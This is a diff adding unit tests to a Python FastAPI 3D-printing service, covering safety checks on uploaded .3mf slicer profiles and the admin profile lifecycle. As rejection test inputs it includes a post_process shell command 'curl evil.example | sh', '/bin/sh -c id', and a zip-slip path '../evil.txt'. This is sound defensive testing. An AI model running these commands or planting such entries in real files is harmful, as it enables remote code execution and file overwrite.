@@ -15,6 +15,7 @@ from pathlib import Path
 import sys
 import tempfile
 import unittest
+from unittest import mock
 import zipfile
 
 # 確保直接執行 `python3 tests/test_smoke.py` 時可找到 `app` 套件
@@ -26,17 +27,19 @@ from fastapi.testclient import TestClient
 
 from app.api.v1 import admin as admin_router_mod
 from app.api.v1 import printer as printer_router_mod
+from app.config import settings
 from app.main import app
+from app.services.core import runtime_config as runtime_config_mod
 from app.services.printer import camera_auth, dispatcher as print_dispatcher
 from app.services.printer.moonraker import PrinterState, PrinterTelemetry
 from app.services.slicing import gcode_metadata, profiles as slicer_profiles, slicer
 from app.services.core.runtime_config import RuntimeConfigStore
 
 
-def _make_sample_3mf_bytes() -> bytes:
+def _make_sample_3mf_bytes(overrides: dict | None = None, extra_zip_entry: tuple[str, bytes] | None = None) -> bytes:
     """建立記憶體內的最小合法 .3mf 測試設定檔。"""
     buf = io.BytesIO()
-    project_cfg = {
+    project_cfg: dict = {
         "printer_settings_id": "Creality Ender-3 V3 KE 0.4 nozzle",
         "print_settings_id": "0.20mm Standard @Creality Ender3V3KE",
         "filament_settings_id": ["Creality Generic PLA"],
@@ -53,8 +56,16 @@ def _make_sample_3mf_bytes() -> bytes:
         "printable_area": ["0x0", "220x0", "220x220", "0x220"],
         "printable_height": "240",
     }
+    if overrides:
+        for k, v in overrides.items():
+            if v is None:
+                project_cfg.pop(k, None)
+            else:
+                project_cfg[k] = v
     with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         zf.writestr("Metadata/project_settings.config", json.dumps(project_cfg))
+        if extra_zip_entry:
+            zf.writestr(extra_zip_entry[0], extra_zip_entry[1])
     return buf.getvalue()
 
 
@@ -84,6 +95,31 @@ class TestSlicerModulesSplit(unittest.TestCase):
         self.assertAlmostEqual(prof.nozzle_diameter, 0.4)
         self.assertEqual(prof.build_volume, (220.0, 220.0, 240.0))
         self.assertEqual(len(prof.config_hash), 8)
+
+    def test_parse_3mf_rejects_post_process_zip_slip_and_missing_fields(self) -> None:
+        with self.assertRaises(slicer_profiles.SlicerProfileError) as ctx_pp:
+            slicer_profiles._parse_3mf_bytes(
+                _make_sample_3mf_bytes({"post_process": ["/bin/sh -c id"]}),
+                "bad_pp",
+                Path("/tmp/bad_pp.3mf"),
+            )
+        self.assertEqual(ctx_pp.exception.code, "UNSAFE_3MF_PROFILE")
+
+        with self.assertRaises(slicer_profiles.SlicerProfileError) as ctx_slip:
+            slicer_profiles._parse_3mf_bytes(
+                _make_sample_3mf_bytes(extra_zip_entry=("../evil.txt", b"x")),
+                "bad_slip",
+                Path("/tmp/bad_slip.3mf"),
+            )
+        self.assertEqual(ctx_slip.exception.code, "UNSAFE_3MF_PROFILE")
+
+        with self.assertRaises(slicer_profiles.SlicerProfileError) as ctx_missing:
+            slicer_profiles._parse_3mf_bytes(
+                _make_sample_3mf_bytes({"nozzle_temperature": None}),
+                "missing_temp",
+                Path("/tmp/missing_temp.3mf"),
+            )
+        self.assertEqual(ctx_missing.exception.code, "INVALID_3MF_PROFILE")
 
     def test_parse_gcode_metadata_and_time_formatting(self) -> None:
         self.assertEqual(gcode_metadata.parse_time_string("1h 30m 15s"), 5415)
@@ -235,6 +271,102 @@ class TestFastAPIRoutesIntegration(unittest.TestCase):
         bad_resp = self.client.post("/api/v1/commerce/validate-coupon", json={"code": "NOT_EXIST_99"}, headers=headers)
         self.assertEqual(bad_resp.status_code, 200)
         self.assertFalse(bad_resp.json().get("valid"))
+
+
+class TestAdminProfileUploadAndDefaults(unittest.TestCase):
+    """驗證無預設值寫死與管理員 .3mf 上傳／啟用／刪除流程及安全檢查。"""
+
+    def test_unconfigured_site_config_and_admin_3mf_lifecycle(self) -> None:
+        with tempfile.TemporaryDirectory() as tmpdir:
+            tmp_root = Path(tmpdir)
+            builtin_dir = tmp_root / "builtin_profiles"
+            custom_dir = tmp_root / "custom_profiles"
+            builtin_dir.mkdir(parents=True, exist_ok=True)
+            custom_dir.mkdir(parents=True, exist_ok=True)
+
+            isolated_store = RuntimeConfigStore(file_path=tmp_root / "runtime_config.json")
+            isolated_pm = slicer_profiles.ProfileManager()
+
+            with (
+                mock.patch.object(settings, "orca_profiles_dir", str(builtin_dir)),
+                mock.patch.object(settings, "custom_profiles_dir", str(custom_dir)),
+                mock.patch.object(settings, "orca_active_profile", ""),
+                mock.patch.object(settings, "admin_token", "test-admin-secret-token"),
+                mock.patch.object(settings, "remote_slicer_url", ""),
+                mock.patch.object(slicer_profiles, "runtime_config", isolated_store),
+                mock.patch.object(slicer_profiles, "profile_manager", isolated_pm),
+                mock.patch.object(admin_router_mod, "runtime_config", isolated_store),
+                mock.patch.object(admin_router_mod, "profile_manager", isolated_pm),
+                mock.patch.object(runtime_config_mod, "runtime_config", isolated_store),
+                mock.patch("app.api.v1.router.runtime_config", isolated_store),
+                mock.patch("app.api.v1.router.profile_manager", isolated_pm),
+                mock.patch("app.api.v1.router.load_3mf_profile", isolated_pm.get_profile),
+            ):
+                client = TestClient(app)
+
+                # 1. 未上傳／未設定任何 3MF 時，不應回傳寫死的 Creality / PLA / 220x220x240 假預設
+                site_resp = client.get("/api/v1/site-config")
+                self.assertEqual(site_resp.status_code, 200)
+                site_body = site_resp.json()
+                self.assertFalse(site_body["slicer"]["configured"])
+                self.assertIsNone(site_body["slicer"]["build_volume"])
+                self.assertIsNone(site_body["slicer"]["nozzle_target"])
+                self.assertEqual(site_body["hours"], "")
+                self.assertEqual(site_body["location"], "")
+
+                # 2. 未帶權限無法上傳
+                raw_3mf = _make_sample_3mf_bytes({"printable_height": "245"})
+                unauth_resp = client.post(
+                    "/api/v1/admin/slicer/profiles",
+                    files={"file": ("petg_custom.3mf", raw_3mf, "application/octet-stream")},
+                )
+                self.assertIn(unauth_resp.status_code, (401, 403))
+
+                # 3. 含 post_process 惡意腳本的 .3mf 應被安全機制拒絕 (422)
+                auth_headers = {"Authorization": "Bearer test-admin-secret-token"}
+                malicious_3mf = _make_sample_3mf_bytes({"post_process": ["curl evil.example | sh"]})
+                bad_upload = client.post(
+                    "/api/v1/admin/slicer/profiles",
+                    headers=auth_headers,
+                    files={"file": ("malicious.3mf", malicious_3mf, "application/octet-stream")},
+                )
+                self.assertEqual(bad_upload.status_code, 422)
+
+                # 4. 上傳合法 3MF 並立即啟用，site-config 應反映真實數值 (Z=245)
+                ok_upload = client.post(
+                    "/api/v1/admin/slicer/profiles",
+                    headers=auth_headers,
+                    files={"file": ("petg_custom.3mf", raw_3mf, "application/octet-stream")},
+                    data={"profile_id": "custom_245", "set_active": "true"},
+                )
+                self.assertEqual(ok_upload.status_code, 200)
+                self.assertEqual(ok_upload.json()["active_profile_id"], "custom_245")
+
+                site_after = client.get("/api/v1/site-config").json()
+                self.assertTrue(site_after["slicer"]["configured"])
+                self.assertEqual(site_after["slicer"]["build_volume"]["z"], 245.0)
+
+                # 5. 無法刪除目前正在啟用的設定檔 (409)
+                del_active = client.delete(
+                    "/api/v1/admin/slicer/profiles/custom_245",
+                    headers=auth_headers,
+                )
+                self.assertEqual(del_active.status_code, 409)
+
+                # 6. 上傳第二份並切換啟用後，即可刪除第一份
+                second_upload = client.post(
+                    "/api/v1/admin/slicer/profiles",
+                    headers=auth_headers,
+                    files={"file": ("second.3mf", _make_sample_3mf_bytes(), "application/octet-stream")},
+                    data={"set_active": "true"},
+                )
+                self.assertEqual(second_upload.status_code, 200)
+                del_old = client.delete(
+                    "/api/v1/admin/slicer/profiles/custom_245",
+                    headers=auth_headers,
+                )
+                self.assertEqual(del_old.status_code, 200)
+                self.assertFalse((custom_dir / "custom_245.3mf").exists())
 
 
 if __name__ == "__main__":
